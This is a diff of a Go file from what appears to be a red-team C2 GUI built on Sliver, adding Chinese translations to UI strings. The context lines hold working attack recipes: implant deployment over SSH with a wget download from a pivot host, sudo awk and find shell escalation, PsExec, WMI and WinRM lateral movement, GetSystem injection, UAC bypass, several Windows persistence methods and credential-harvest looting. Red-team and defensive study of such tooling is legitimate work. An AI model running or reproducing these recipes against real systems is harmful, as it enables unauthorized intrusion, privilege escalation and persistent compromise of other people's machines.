@@ -48,7 +48,7 @@ func (a *App) ScriptSSHDeploy(sessionID, targetHost string, targetPort int, user
 	// Step 1: Read the beacon file locally
 	beaconData, err := readLocalFile(beaconPath)
 	if err != nil {
-		return ScriptResult{Error: fmt.Sprintf("cannot read beacon file: %v", err)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("cannot read beacon file: %v", "无法读取信标文件：%v"), err)}
 	}
 
 	// Step 2: Upload beacon to the pivot session's /tmp
@@ -60,7 +60,7 @@ func (a *App) ScriptSSHDeploy(sessionID, targetHost string, targetPort int, user
 		Request: &commonpb.Request{SessionID: sessionID},
 	})
 	if err != nil {
-		return ScriptResult{Error: fmt.Sprintf("upload to pivot failed: %v", err)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("upload to pivot failed: %v", "上传到 Pivot 失败：%v"), err)}
 	}
 
 	// Step 3: Make it executable
@@ -69,7 +69,7 @@ func (a *App) ScriptSSHDeploy(sessionID, targetHost string, targetPort int, user
 		FileMode: "0755",
 		Request:  &commonpb.Request{SessionID: sessionID},
 	}); cerr != nil {
-		return ScriptResult{Error: fmt.Sprintf("chmod failed: %v", cerr)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("chmod failed: %v", "chmod 失败：%v"), cerr)}
 	}
 
 	// Step 4: Start HTTP server on pivot to serve the beacon (random port,
@@ -84,7 +84,7 @@ func (a *App) ScriptSSHDeploy(sessionID, targetHost string, targetPort int, user
 	fileName := fmt.Sprintf(".deploy_%d", time.Now().UnixNano()%100000)
 	pivotIP, iperr := a.getPivotInternalIP(sessionID)
 	if iperr != nil {
-		return ScriptResult{Error: fmt.Sprintf("cannot determine pivot IP: %v", iperr)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("cannot determine pivot IP: %v", "无法确定 Pivot IP：%v"), iperr)}
 	}
 	downloadCmd := fmt.Sprintf("wget -q http://%s:%d/%s -O /tmp/%s", pivotIP, httpPort, filepath_Base(remotePath), fileName)
 	chmodCmd := fmt.Sprintf("chmod +x /tmp/%s", fileName)
@@ -120,12 +120,12 @@ func (a *App) ScriptSSHDeploy(sessionID, targetHost string, targetPort int, user
 
 	output := ""
 	if err1 != nil {
-		output += fmt.Sprintf("[!] download step failed: %v\n", err1)
+		output += fmt.Sprintf(a.uiText("[!] download step failed: %v\n", "[!] 下载步骤失败：%v\n"), err1)
 	} else if resp1 != nil {
 		output += resp1.StdOut + resp1.StdErr
 	}
 	if err2 != nil {
-		output += fmt.Sprintf("[!] chmod step failed: %v\n", err2)
+		output += fmt.Sprintf(a.uiText("[!] chmod step failed: %v\n", "[!] chmod 步骤失败：%v\n"), err2)
 	} else if resp2 != nil {
 		output += resp2.StdOut + resp2.StdErr
 	}
@@ -133,12 +133,12 @@ func (a *App) ScriptSSHDeploy(sessionID, targetHost string, targetPort int, user
 		output += resp3.StdOut + resp3.StdErr
 	}
 	if err != nil {
-		return ScriptResult{Error: fmt.Sprintf("ssh exec failed: %v", err), Output: output}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("ssh exec failed: %v", "SSH 执行失败：%v"), err), Output: output}
 	}
 
 	return ScriptResult{
 		Success: true,
-		Output:  fmt.Sprintf("Beacon deployed on %s@%s via SSH\n%s", user, targetHost, output),
+		Output:  fmt.Sprintf(a.uiText("Beacon deployed on %s@%s via SSH\n%s", "信标已通过 SSH 部署到 %s@%s\n%s"), user, targetHost, output),
 	}
 }
 
@@ -192,15 +192,15 @@ func (a *App) ScriptSSHCheck(sessionID, targetHost string, targetPort int, user,
 		Request:  &commonpb.Request{SessionID: sessionID},
 	})
 	if err != nil {
-		return ScriptResult{Error: fmt.Sprintf("cannot SSH to %s: %v", targetHost, err)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("cannot SSH to %s: %v", "无法通过 SSH 连接到 %s：%v"), targetHost, err)}
 	}
 	if resp.StdErr != "" && !strings.Contains(resp.StdOut, "uid=") {
-		return ScriptResult{Error: fmt.Sprintf("SSH auth failed: %s", resp.StdErr)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("SSH auth failed: %s", "SSH 认证失败：%s"), resp.StdErr)}
 	}
 
 	return ScriptResult{
 		Success: true,
-		Output:  fmt.Sprintf("SSH connectivity confirmed to %s@%s\nResponse: %s\nUse SSH Deploy or Spawn Linux with a beacon path/listener to deploy an agent.", user, targetHost, resp.StdOut),
+		Output:  fmt.Sprintf(a.uiText("SSH connectivity confirmed to %s@%s\nResponse: %s\nUse SSH Deploy or Spawn Linux with a beacon path/listener to deploy an agent.", "已确认到 %s@%s 的 SSH 连接\n响应：%s\n请使用 SSH Deploy 或 Spawn Linux，并提供信标路径/监听器来部署代理。"), user, targetHost, resp.StdOut),
 	}
 }
 
@@ -239,14 +239,14 @@ func (a *App) ScriptSudoExploit(sessionID, method string) ScriptResult {
 	case "awk":
 		cmd = "sudo awk 'BEGIN {system(\"/bin/bash\")}'"
 	default:
-		return ScriptResult{Error: fmt.Sprintf("unknown method: %s (use: find, vim, awk)", method)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("unknown method: %s (use: find, vim, awk)", "未知方法：%s（可用：find、vim、awk）"), method)}
 	}
 
 	output, ferr := a.executeShellCmd(sessionID, cmd+" -c 'id && whoami'")
 	if ferr != nil {
 		return ScriptResult{Error: ferr.Error(), Output: output}
 	}
-	return ScriptResult{Success: true, Output: fmt.Sprintf("Attempted: %s\nOutput: %s", cmd, output)}
+	return ScriptResult{Success: true, Output: fmt.Sprintf(a.uiText("Attempted: %s\nOutput: %s", "已尝试：%s\n输出：%s"), cmd, output)}
 }
 
 // ─── Persistence Scripts ──────────────────────────────────────────────────────
@@ -388,7 +388,7 @@ func (a *App) ScriptPsExec(sessionID, targetHost string, targetPort int, user, p
 	if ferr != nil {
 		return ScriptResult{Error: ferr.Error(), Output: output}
 	}
-	return ScriptResult{Success: true, Output: fmt.Sprintf("PsExec to %s:\n%s", targetHost, output)}
+	return ScriptResult{Success: true, Output: fmt.Sprintf(a.uiText("PsExec to %s:\n%s", "PsExec 目标 %s：\n%s"), targetHost, output)}
 }
 
 // ScriptWMIExec runs a command via WMI on a remote Windows host.
@@ -402,7 +402,7 @@ func (a *App) ScriptWMIExec(sessionID, targetHost string, targetPort int, user, 
 	if ferr != nil {
 		return ScriptResult{Error: ferr.Error(), Output: output}
 	}
-	return ScriptResult{Success: true, Output: fmt.Sprintf("WMI Exec on %s:\n%s", targetHost, output)}
+	return ScriptResult{Success: true, Output: fmt.Sprintf(a.uiText("WMI Exec on %s:\n%s", "WMI 执行目标 %s：\n%s"), targetHost, output)}
 }
 
 // ScriptWinRMExec runs a command via WinRM (PowerShell Remoting).
@@ -425,7 +425,7 @@ func (a *App) ScriptWinRMExec(sessionID, targetHost string, targetPort int, user
 	if ferr != nil {
 		return ScriptResult{Error: ferr.Error(), Output: output}
 	}
-	return ScriptResult{Success: true, Output: fmt.Sprintf("WinRM on %s:\n%s", targetHost, output)}
+	return ScriptResult{Success: true, Output: fmt.Sprintf(a.uiText("WinRM on %s:\n%s", "WinRM 目标 %s：\n%s"), targetHost, output)}
 }
 
 // ScriptSCDeploy creates and starts a remote service.
@@ -441,7 +441,7 @@ func (a *App) ScriptSCDeploy(sessionID, targetHost string, targetPort int, user,
 	if ferr != nil {
 		return ScriptResult{Error: ferr.Error(), Output: output}
 	}
-	return ScriptResult{Success: true, Output: fmt.Sprintf("Service %s on %s:\n%s", svcName, targetHost, output)}
+	return ScriptResult{Success: true, Output: fmt.Sprintf(a.uiText("Service %s on %s:\n%s", "服务 %s（%s）：\n%s"), svcName, targetHost, output)}
 }
 
 // ScriptSMBUploadExec copies a beacon via SMB C$ share then executes it.
@@ -458,7 +458,7 @@ func (a *App) ScriptSMBUploadExec(sessionID, targetHost string, targetPort int, 
 	if ferr != nil {
 		return ScriptResult{Error: ferr.Error(), Output: output}
 	}
-	return ScriptResult{Success: true, Output: fmt.Sprintf("SMB+Exec to %s:\n%s", targetHost, output)}
+	return ScriptResult{Success: true, Output: fmt.Sprintf(a.uiText("SMB+Exec to %s:\n%s", "SMB+Exec 目标 %s：\n%s"), targetHost, output)}
 }
 
 // ─── Windows Privilege Escalation ─────────────────────────────────────────────
@@ -496,16 +496,16 @@ func (a *App) ScriptTokenImpersonate(sessionID, targetUser string) ScriptResult 
 		if ferr != nil {
 			return ScriptResult{Error: ferr.Error(), Output: output}
 		}
-		return ScriptResult{Success: true, Output: "Token info:\n" + output}
+		return ScriptResult{Success: true, Output: a.uiText("Token info:\n", "令牌信息：\n") + output}
 	}
 	_, err = client.RPC.Impersonate(a.ctx, &sliverpb.ImpersonateReq{
 		Username: targetUser,
 		Request:  &commonpb.Request{SessionID: sessionID},
 	})
 	if err != nil {
-		return ScriptResult{Error: fmt.Sprintf("impersonate failed: %v", err)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("impersonate failed: %v", "模拟令牌失败：%v"), err)}
 	}
-	return ScriptResult{Success: true, Output: fmt.Sprintf("[+] Impersonating %s", targetUser)}
+	return ScriptResult{Success: true, Output: fmt.Sprintf(a.uiText("[+] Impersonating %s", "[+] 正在模拟 %s"), targetUser)}
 }
 
 // ScriptGetSystem attempts SYSTEM escalation.
@@ -513,11 +513,11 @@ func (a *App) ScriptTokenImpersonate(sessionID, targetUser string) ScriptResult 
 func (a *App) ScriptGetSystem(sessionID, profile string) ScriptResult {
 	a.audit.log("script-getsystem", sessionID, profile)
 	if profile == "" {
-		return ScriptResult{Error: "Provide a profile name (a saved implant profile)"}
+		return ScriptResult{Error: a.uiText("Provide a profile name (a saved implant profile)", "请提供配置名称（已保存的植入体配置）")}
 	}
 	cfg, err := a.profileConfig(profile)
 	if err != nil {
-		return ScriptResult{Error: fmt.Sprintf("profile lookup failed: %v", err)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("profile lookup failed: %v", "配置查询失败：%v"), err)}
 	}
 	if warn := a.checkProfileListener(profile); warn != "" {
 		return ScriptResult{Error: warn}
@@ -532,13 +532,13 @@ func (a *App) ScriptGetSystem(sessionID, profile string) ScriptResult {
 		Request:        &commonpb.Request{SessionID: sessionID},
 	})
 	if err != nil {
-		return ScriptResult{Error: fmt.Sprintf("getsystem failed: %v", err)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("getsystem failed: %v", "GetSystem 失败：%v"), err)}
 	}
 	a.UpdateKillChain("privesc")
 	if sess, e := a.requireSession(sessionID); e == nil {
 		a.AddIOC(sess.Hostname, "file", "spoolsv.exe (injected)", "GetSystem shellcode injection")
 	}
-	return ScriptResult{Success: true, Output: "[+] GetSystem requested. Watch for new SYSTEM session."}
+	return ScriptResult{Success: true, Output: a.uiText("[+] GetSystem requested. Watch for new SYSTEM session.", "[+] 已请求 GetSystem，请关注新的 SYSTEM 会话。")}
 }
 
 // ScriptUACBypass attempts UAC bypass via fodhelper/eventvwr.
@@ -556,7 +556,7 @@ func (a *App) ScriptUACBypass(sessionID, beaconPath string) ScriptResult {
 	if !a.targetFileExists(sessionID, beaconPath) {
 		copyCmd := fmt.Sprintf(`powershell -Command "Copy-Item -Path (Get-Process -Id $PID).Path -Destination '%s' -Force"`, beaconPath)
 		if _, err := a.executeShellCmd(sessionID, copyCmd); err != nil || !a.targetFileExists(sessionID, beaconPath) {
-			return ScriptResult{Error: fmt.Sprintf("no beacon staged at %s — run 'spawn <os> <arch> <profile>' first to stage an implant, then retry UAC Bypass.", beaconPath)}
+			return ScriptResult{Error: fmt.Sprintf(a.uiText("no beacon staged at %s — run 'spawn <os> <arch> <profile>' first to stage an implant, then retry UAC Bypass.", "%s 上没有已投放的信标 — 请先运行 'spawn <os> <arch> <profile>' 投放植入体，然后重试 UAC Bypass。"), beaconPath)}
 		}
 	}
 	cmds := []string{
@@ -601,7 +601,7 @@ func (a *App) ScriptPersistRegRun(sessionID, beaconPath, name string) ScriptResu
 	a.UpdateKillChain("persistence")
 	a.AddIOC(sess.Hostname, "regkey", `HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run\`+name, "Persist: Registry Run key")
 	a.AddIOC(sess.Hostname, "file", beaconPath, "Persist: implant binary")
-	return ScriptResult{Success: true, Output: fmt.Sprintf("Registry Run key added:\n%s", output)}
+	return ScriptResult{Success: true, Output: fmt.Sprintf(a.uiText("Registry Run key added:\n%s", "注册表 Run 键已添加：\n%s"), output)}
 }
 
 // ScriptPersistSchedTask creates a scheduled task.
@@ -625,7 +625,7 @@ func (a *App) ScriptPersistSchedTask(sessionID, beaconPath, taskName string) Scr
 	a.UpdateKillChain("persistence")
 	a.AddIOC(sess.Hostname, "schtask", taskName, "Persist: Scheduled task")
 	a.AddIOC(sess.Hostname, "file", beaconPath, "Persist: implant binary")
-	return ScriptResult{Success: true, Output: fmt.Sprintf("Scheduled task:\n%s", output)}
+	return ScriptResult{Success: true, Output: fmt.Sprintf(a.uiText("Scheduled task:\n%s", "计划任务：\n%s"), output)}
 }
 
 // ScriptPersistService installs a Windows service.
@@ -654,7 +654,7 @@ func (a *App) ScriptPersistService(sessionID, beaconPath, svcName string) Script
 	a.UpdateKillChain("persistence")
 	a.AddIOC(sess.Hostname, "service", svcName, "Persist: Windows service")
 	a.AddIOC(sess.Hostname, "file", beaconPath, "Persist: implant binary")
-	return ScriptResult{Success: true, Output: fmt.Sprintf("Service %s:\n%s", svcName, output)}
+	return ScriptResult{Success: true, Output: fmt.Sprintf(a.uiText("Service %s:\n%s", "服务 %s：\n%s"), svcName, output)}
 }
 
 // ScriptPersistWMI creates a WMI event subscription for persistence.
@@ -695,7 +695,7 @@ func (a *App) ScriptPersistStartup(sessionID, beaconPath string) ScriptResult {
 	a.UpdateKillChain("persistence")
 	a.AddIOC(sess.Hostname, "file", `C:\ProgramData\Microsoft\Windows\Start Menu\Programs\Startup\update.exe`, "Persist: Startup folder")
 	a.AddIOC(sess.Hostname, "file", beaconPath, "Persist: implant binary")
-	return ScriptResult{Success: true, Output: fmt.Sprintf("Startup folder:\n%s", output)}
+	return ScriptResult{Success: true, Output: fmt.Sprintf(a.uiText("Startup folder:\n%s", "启动文件夹：\n%s"), output)}
 }
 
 // ─── Windows Credential Harvesting ────────────────────────────────────────────
@@ -815,7 +815,7 @@ func (a *App) requireSession(sessionID string) (*clientpb.Session, error) {
 	if len(short) > 8 {
 		short = short[:8]
 	}
-	return nil, fmt.Errorf("agent %s is not an interactive session — Script Manager recipes need a session (a beacon queues tasks with delayed output). Interact via a session, or task the beacon from its own console", short)
+	return nil, fmt.Errorf(a.uiText("agent %s is not an interactive session — Script Manager recipes need a session (a beacon queues tasks with delayed output). Interact via a session, or task the beacon from its own console", "代理 %s 不是交互会话 — 脚本管理器配方需要会话（信标会排队执行任务并延迟输出）。请通过会话交互，或在信标自己的控制台中下发任务"), short)
 }
 
 // executeShellCmd runs a shell command on the agent and returns its combined
@@ -872,7 +872,7 @@ func (a *App) getPivotInternalIP(sessionID string) (string, error) {
 		Request: &commonpb.Request{SessionID: sessionID},
 	})
 	if err != nil {
-		return "", fmt.Errorf("ifconfig on pivot failed: %v", err)
+		return "", fmt.Errorf(a.uiText("ifconfig on pivot failed: %v", "在 Pivot 上执行 ifconfig 失败：%v"), err)
 	}
 	for _, iface := range resp.NetInterfaces {
 		for _, addr := range iface.IPAddresses {
@@ -889,7 +889,7 @@ func (a *App) getPivotInternalIP(sessionID string) (string, error) {
 			}
 		}
 	}
-	return "", fmt.Errorf("no private LAN IPv4 found on the pivot session — specify the pivot IP manually")
+	return "", fmt.Errorf("%s", a.uiText("no private LAN IPv4 found on the pivot session — specify the pivot IP manually", "Pivot 会话上未找到私有 LAN IPv4 — 请手动指定 Pivot IP"))
 }
 
 func filepath_Base(path string) string {
@@ -967,14 +967,14 @@ func (a *App) waitForNewAgent(before map[string]bool, timeout time.Duration) str
 		if ss, e := client.RPC.GetSessions(a.ctx, &commonpb.Empty{}); e == nil {
 			for _, s := range ss.Sessions {
 				if !before[s.ID] {
-					return fmt.Sprintf("session %.8s on %s (%s)", s.ID, s.Hostname, s.Username)
+					return fmt.Sprintf(a.uiText("session %.8s on %s (%s)", "会话 %.8s（%s，%s）"), s.ID, s.Hostname, s.Username)
 				}
 			}
 		}
 		if bb, e := client.RPC.GetBeacons(a.ctx, &commonpb.Empty{}); e == nil {
 			for _, b := range bb.Beacons {
 				if !before[b.ID] {
-					return fmt.Sprintf("beacon %.8s on %s (%s)", b.ID, b.Hostname, b.Username)
+					return fmt.Sprintf(a.uiText("beacon %.8s on %s (%s)", "信标 %.8s（%s，%s）"), b.ID, b.Hostname, b.Username)
 				}
 			}
 		}
@@ -1022,9 +1022,9 @@ func (a *App) saveHarvestToLoot(sessionID, scriptName, output string) string {
 		},
 	})
 	if err != nil {
-		return fmt.Sprintf("\n[!] Failed to save harvest to Loot: %v", err)
+		return fmt.Sprintf(a.uiText("\n[!] Failed to save harvest to Loot: %v", "\n[!] 将收集结果保存到战利品库失败：%v"), err)
 	}
-	return fmt.Sprintf("\n[+] Harvest output saved to Teamserver Loot as '%s'", lootName)
+	return fmt.Sprintf(a.uiText("\n[+] Harvest output saved to Teamserver Loot as '%s'", "\n[+] 收集输出已保存到 Teamserver 战利品库，文件名 '%s'"), lootName)
 }
 
 // ─── List available scripts (for the panel) ──────────────────────────────────
@@ -1315,6 +1315,7 @@ func (a *App) ListScripts() []ScriptInfo {
 
 // ScriptPreview formats and returns the exact steps/commands for a recipe without executing them.
 func (a *App) ScriptPreview(sessionID, method string, params map[string]string) ScriptResult {
+	lang := a.currentLanguage()
 	if params == nil {
 		params = map[string]string{}
 	}
@@ -1573,12 +1574,12 @@ func (a *App) ScriptPreview(sessionID, method string, params map[string]string) 
 		sb.WriteString("  systeminfo, whoami /all, net localgroup Administrators, ipconfig /all, netstat -ano, net start, AntiVirusProduct, firewall\n")
 
 	default:
-		return ScriptResult{Error: "Unknown script: " + method}
+		return ScriptResult{Error: localizedText(lang, "Unknown script: ", "未知脚本：") + method}
 	}
 
 	return ScriptResult{
 		Success: true,
-		Output:  sb.String(),
+		Output:  localizeScriptPreview(lang, sb.String()),
 	}
 }
 
@@ -1595,7 +1596,7 @@ func (a *App) ScriptSpawnLinux(sessionID, targetHost string, targetPort int, use
 		targetPort = 22
 	}
 	if listenerURL == "" {
-		return ScriptResult{Error: "Provide listener C2 URL (e.g. mtls://192.168.50.30:8443 or http://10.10.10.1:8080)"}
+		return ScriptResult{Error: a.uiText("Provide listener C2 URL (e.g. mtls://192.168.50.30:8443 or http://10.10.10.1:8080)", "请提供监听器 C2 URL（例如 mtls://192.168.50.30:8443 或 http://10.10.10.1:8080）")}
 	}
 	a.audit.log("script-spawn-linux", sessionID, fmt.Sprintf("→ %s@%s via %s", user, targetHost, listenerURL))
 
@@ -1606,7 +1607,7 @@ func (a *App) ScriptSpawnLinux(sessionID, targetHost string, targetPort int, use
 	// Generate a fresh implant
 	implantData, implantName, err := a.autoGenerate("linux", "amd64", listenerURL, true)
 	if err != nil {
-		return ScriptResult{Error: fmt.Sprintf("generation failed: %v", err)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("generation failed: %v", "生成失败：%v"), err)}
 	}
 
 	// Upload to pivot
@@ -1615,7 +1616,7 @@ func (a *App) ScriptSpawnLinux(sessionID, targetHost string, targetPort int, use
 		Path: remotePath, Data: implantData, IsIOC: false,
 		Request: &commonpb.Request{SessionID: sessionID},
 	}); err != nil {
-		return ScriptResult{Error: fmt.Sprintf("upload to pivot failed: %v", err)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("upload to pivot failed: %v", "上传到 Pivot 失败：%v"), err)}
 	}
 	_, _ = client.RPC.Chmod(a.ctx, &sliverpb.ChmodReq{
 		Path: remotePath, FileMode: "0755",
@@ -1625,7 +1626,7 @@ func (a *App) ScriptSpawnLinux(sessionID, targetHost string, targetPort int, use
 	// Serve from pivot
 	pivotIP, iperr := a.getPivotInternalIP(sessionID)
 	if iperr != nil {
-		return ScriptResult{Error: fmt.Sprintf("cannot determine pivot IP: %v", iperr)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("cannot determine pivot IP: %v", "无法确定 Pivot IP：%v"), iperr)}
 	}
 	httpPort := pivotHTTPPort()
 	_, _ = a.executeShellCmd(sessionID, pivotServeCmd(httpPort))
@@ -1646,9 +1647,9 @@ func (a *App) ScriptSpawnLinux(sessionID, targetHost string, targetPort int, use
 		out = resp.StdOut + resp.StdErr
 	}
 	if err != nil {
-		return ScriptResult{Error: fmt.Sprintf("deploy failed: %v\n%s", err, out)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("deploy failed: %v\n%s", "部署失败：%v\n%s"), err, out)}
 	}
-	return ScriptResult{Success: true, Output: fmt.Sprintf("[+] Spawned beacon on %s@%s\n[+] C2: %s\n[+] A new beacon will appear in the GUI shortly.\n%s", user, targetHost, listenerURL, out)}
+	return ScriptResult{Success: true, Output: fmt.Sprintf(a.uiText("[+] Spawned beacon on %s@%s\n[+] C2: %s\n[+] A new beacon will appear in the GUI shortly.\n%s", "[+] 已在 %s@%s 上生成信标\n[+] C2：%s\n[+] 新信标很快会出现在 GUI 中。\n%s"), user, targetHost, listenerURL, out)}
 }
 
 // ScriptSpawnWindows generates a fresh Windows beacon and deploys via PsExec-style.
@@ -1659,7 +1660,7 @@ func (a *App) ScriptSpawnWindows(sessionID, targetHost string, targetPort int, u
 		return ScriptResult{Error: err.Error()}
 	}
 	if listenerURL == "" {
-		return ScriptResult{Error: "Provide listener C2 URL (e.g. mtls://10.10.10.1:8443 or http://10.10.10.1:8080)"}
+		return ScriptResult{Error: a.uiText("Provide listener C2 URL (e.g. mtls://10.10.10.1:8443 or http://10.10.10.1:8080)", "请提供监听器 C2 URL（例如 mtls://10.10.10.1:8443 或 http://10.10.10.1:8080）")}
 	}
 	a.audit.log("script-spawn-windows", sessionID, fmt.Sprintf("→ %s@%s via %s", user, targetHost, listenerURL))
 
@@ -1670,7 +1671,7 @@ func (a *App) ScriptSpawnWindows(sessionID, targetHost string, targetPort int, u
 	// Generate a fresh Windows implant
 	implantData, implantName, err := a.autoGenerate("windows", "amd64", listenerURL, true)
 	if err != nil {
-		return ScriptResult{Error: fmt.Sprintf("generation failed: %v", err)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("generation failed: %v", "生成失败：%v"), err)}
 	}
 
 	// Upload to current session (the pivot)
@@ -1679,7 +1680,7 @@ func (a *App) ScriptSpawnWindows(sessionID, targetHost string, targetPort int, u
 		Path: localRemote, Data: implantData, IsIOC: false,
 		Request: &commonpb.Request{SessionID: sessionID},
 	}); err != nil {
-		return ScriptResult{Error: fmt.Sprintf("upload to pivot failed: %v", err)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("upload to pivot failed: %v", "上传到 Pivot 失败：%v"), err)}
 	}
 
 	// Copy to target via SMB + create service + start
@@ -1696,7 +1697,7 @@ func (a *App) ScriptSpawnWindows(sessionID, targetHost string, targetPort int, u
 		return ScriptResult{Error: ferr.Error(), Output: output}
 	}
 
-	return ScriptResult{Success: true, Output: fmt.Sprintf("[+] Spawned on %s via PsExec\n[+] Service: %s\n[+] C2: %s\n[+] New beacon incoming...\n%s", targetHost, svcName, listenerURL, output)}
+	return ScriptResult{Success: true, Output: fmt.Sprintf(a.uiText("[+] Spawned on %s via PsExec\n[+] Service: %s\n[+] C2: %s\n[+] New beacon incoming...\n%s", "[+] 已通过 PsExec 在 %s 上生成\n[+] 服务：%s\n[+] C2：%s\n[+] 新信标即将回连…\n%s"), targetHost, svcName, listenerURL, output)}
 }
 
 // checkListenerPorts returns a human-readable warning if none of the given C2
@@ -1705,6 +1706,7 @@ func (a *App) ScriptSpawnWindows(sessionID, targetHost string, targetPort int, u
 // we do not block). This is what turns a silent no-show spawn into an actionable
 // error instead of "will appear shortly" for an implant that can never check in.
 func (a *App) checkListenerPorts(c2URLs []string) string {
+	lang := a.currentLanguage()
 	client, err := a.requireClient()
 	if err != nil {
 		return err.Error()
@@ -1745,8 +1747,9 @@ func (a *App) checkListenerPorts(c2URLs []string) string {
 	if !sawPort {
 		return "" // couldn't resolve any port — don't block
 	}
-	return fmt.Sprintf(
+	return fmt.Sprintf(localizedText(lang,
 		"target C2 %s but no listener is running on that port.\nActive listeners: %s.\nStart a matching listener (Listeners panel, or e.g. `mtls <port>` in the server console) or use a C2 that matches a live listener.",
+		"目标 C2 为 %s，但对应端口上没有正在运行的监听器。\n活动监听器：%s。\n请启动匹配的监听器（“监听器”面板，或在服务器控制台中使用 `mtls <port>`），或改用与活动监听器匹配的 C2。"),
 		strings.Join(wanted, ", "), strings.Join(have, ", "))
 }
 
@@ -1755,7 +1758,7 @@ func (a *App) checkListenerPorts(c2URLs []string) string {
 func (a *App) checkProfileListener(profileName string) string {
 	config, err := a.profileConfig(profileName)
 	if err != nil {
-		return fmt.Sprintf("failed to load profile '%s': %v", profileName, err)
+		return fmt.Sprintf(a.uiText("failed to load profile '%s': %v", "加载配置 '%s' 失败：%v"), profileName, err)
 	}
 	var urls []string
 	for _, c2 := range config.C2 {
@@ -1776,7 +1779,7 @@ func (a *App) autoGenerate(osTarget, arch, profileOrURL string, isBeacon bool) (
 	}
 
 	if profileOrURL == "" {
-		return nil, "", fmt.Errorf("a profile name or C2 URL is required")
+		return nil, "", fmt.Errorf("%s", a.uiText("a profile name or C2 URL is required", "配置名称或 C2 URL 不能为空"))
 	}
 
 	var config *clientpb.ImplantConfig
@@ -1792,7 +1795,7 @@ func (a *App) autoGenerate(osTarget, arch, profileOrURL string, isBeacon bool) (
 	} else {
 		config, err = a.profileConfig(profileOrURL)
 		if err != nil {
-			return nil, "", fmt.Errorf("failed to load profile '%s': %v", profileOrURL, err)
+			return nil, "", fmt.Errorf(a.uiText("failed to load profile '%s': %v", "加载配置 '%s' 失败：%v"), profileOrURL, err)
 		}
 	}
 
@@ -1814,10 +1817,10 @@ func (a *App) autoGenerate(osTarget, arch, profileOrURL string, isBeacon bool) (
 
 	generated, err := client.RPC.Generate(a.ctx, &clientpb.GenerateReq{Config: config})
 	if err != nil {
-		return nil, "", fmt.Errorf("generate from '%s' failed: %v", profileOrURL, err)
+		return nil, "", fmt.Errorf(a.uiText("generate from '%s' failed: %v", "从 '%s' 生成失败：%v"), profileOrURL, err)
 	}
 	if generated.File == nil || len(generated.File.Data) == 0 {
-		return nil, "", fmt.Errorf("generate returned empty implant (source: %s)", profileOrURL)
+		return nil, "", fmt.Errorf(a.uiText("generate returned empty implant (source: %s)", "生成结果为空植入体（来源：%s）"), profileOrURL)
 	}
 
 	implantName := fmt.Sprintf("spawn_%d", time.Now().UnixNano()%1000000)
@@ -1846,7 +1849,7 @@ func (a *App) ScriptSpawnLocal(sessionID, targetOS, arch, profileName string) Sc
 	}
 
 	if profileName == "" {
-		return ScriptResult{Error: "Profile name required.\n\nCreate a profile first:\n  1. GUI → Profiles panel → Create\n  2. Or Server console: profiles new --mtls 10.10.10.1:8443 --os windows --arch amd64 --beacon --name my-profile\n\nThen: spawn windows x64 my-profile"}
+		return ScriptResult{Error: a.uiText("Profile name required.\n\nCreate a profile first:\n  1. GUI → Profiles panel → Create\n  2. Or Server console: profiles new --mtls 10.10.10.1:8443 --os windows --arch amd64 --beacon --name my-profile\n\nThen: spawn windows x64 my-profile", "配置名称不能为空。\n\n请先创建配置：\n  1. GUI → “配置”面板 → 创建\n  2. 或在服务器控制台中执行：profiles new --mtls 10.10.10.1:8443 --os windows --arch amd64 --beacon --name my-profile\n\n然后执行：spawn windows x64 my-profile")}
 	}
 
 	// Resolve OS
@@ -1874,7 +1877,7 @@ func (a *App) ScriptSpawnLocal(sessionID, targetOS, arch, profileName string) Sc
 	// Generate the implant from the profile
 	implantData, implantName, err := a.autoGenerate(targetOS, arch, profileName, true)
 	if err != nil {
-		return ScriptResult{Error: fmt.Sprintf("generation failed: %v", err)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("generation failed: %v", "生成失败：%v"), err)}
 	}
 
 	// Upload to the current session
@@ -1892,7 +1895,7 @@ func (a *App) ScriptSpawnLocal(sessionID, targetOS, arch, profileName string) Sc
 		Request: &commonpb.Request{SessionID: sessionID},
 	})
 	if err != nil {
-		return ScriptResult{Error: fmt.Sprintf("upload failed: %v", err)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("upload failed: %v", "上传失败：%v"), err)}
 	}
 
 	// Make executable (Linux)
@@ -1924,7 +1927,7 @@ func (a *App) ScriptSpawnLocal(sessionID, targetOS, arch, profileName string) Sc
 		Request: &commonpb.Request{SessionID: sessionID},
 	})
 	if err != nil {
-		return ScriptResult{Error: fmt.Sprintf("execution failed: %v", err)}
+		return ScriptResult{Error: fmt.Sprintf(a.uiText("execution failed: %v", "执行失败：%v"), err)}
 	}
 
 	a.UpdateKillChain("access")
@@ -1937,13 +1940,13 @@ func (a *App) ScriptSpawnLocal(sessionID, targetOS, arch, profileName string) Sc
 	if newAgent != "" {
 		return ScriptResult{
 			Success: true,
-			Output: fmt.Sprintf("[+] Spawned %s/%s from profile '%s'\n[+] Path: %s\n[+] Checked in: %s",
+			Output: fmt.Sprintf(a.uiText("[+] Spawned %s/%s from profile '%s'\n[+] Path: %s\n[+] Checked in: %s", "[+] 已生成 %s/%s（配置 '%s'）\n[+] 路径：%s\n[+] 已回连：%s"),
 				targetOS, arch, profileName, remotePath, newAgent),
 		}
 	}
 	return ScriptResult{
 		Success: true,
-		Output: fmt.Sprintf("[+] Spawned %s/%s from profile '%s'\n[+] Path: %s\n[!] No check-in within 12s. If this profile is a beacon, wait for its check-in interval. Otherwise verify the listener is up and matches the profile's C2, and that AV isn't blocking the implant.",
